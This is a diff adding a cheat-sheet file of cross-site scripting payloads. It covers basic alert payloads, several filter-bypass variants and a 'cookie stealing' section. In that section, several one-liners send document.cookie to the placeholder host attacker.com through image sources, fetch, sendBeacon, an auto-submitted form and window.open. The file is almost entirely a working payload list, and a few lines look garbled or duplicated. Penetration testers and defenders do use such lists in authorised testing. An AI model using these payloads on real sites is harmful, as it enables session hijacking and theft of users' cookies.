@@ -1,1 +1,35 @@
+Simple XSS Payloads:
+
+<script>alert('XSS')</script>
+<SCRIPT>alert('XSS');</SCRIPT>
+<img src="data:," onerror=alert('XSS')>
+<svg onload=alert('XSS')>
+javascript:alert('XSS')
+<sCrIpT>alert(document.domain)</sCrIpT>
+
+WAF BYPASS Payloads:
+
+<scriPt>alert(1)</scriPt >
+<scr<script>ipt>alert(1)</scr<script>ipt>
+<scri%00pt>alert(1)</scri%00pt>
+ giapptascript:alert(1)
+ <sCrIpt>alert(1)</sCriPt>
+ <img src="data:," onerror='alert(1)'>
+ <img src="data:," onerror=`alert(1)`>
+ <img 	 src="data:," 
+ onerror=alert(1)>
+ <img 	 src="data:," 
+ onerror=alert(1)>
+<scriPt>alert(1)</scriPt >
+
+Cookie Stealing Technique:
+
+<script>alert(document.cookie)</script>
+<script>new Image().src='http://attacker.com/steal?cookie='+document.cookie;</script>
+<img src="data:," onerror="this.src='http://attacker.com/steal?c='+document.cookie">
+<svg onload="fetch('//attacker.com/?c='+document.cookie)"></svg>
+<script>navigator.sendBeacon('//attacker.com/beacon', document.cookie)</script>
+<form action="//attacker.com/"><input type=hidden name=c value=""><input type=submit></form><script>document.forms[0].c.value=document.cookie;document.forms[0].submit();</script>
+<a href=# onclick="window.open('//attacker.com/?'+document.cookie)">Click to steal (DON'T)</a>
+
 
